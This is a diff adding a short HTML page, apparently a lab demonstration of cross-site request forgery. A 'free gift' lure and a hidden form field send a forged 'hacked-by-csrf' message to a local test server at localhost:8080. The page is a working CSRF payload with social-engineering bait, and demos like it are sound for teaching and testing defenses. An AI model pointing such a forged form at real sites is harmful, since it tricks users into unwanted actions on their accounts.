@@ -1,0 +1,16 @@
+<!DOCTYPE html>
+<html>
+<head>
+    <title>CSRF Attack Demo</title>
+</head>
+<body>
+
+<h2>Click here for a free gift 🎁</h2>
+
+<form action="http://localhost:8080/hello" method="GET">
+    <input type="hidden" name="message" value="hacked-by-csrf" />
+    <input type="submit" value="Claim Gift" />
+</form>
+
+</body>
+</html>
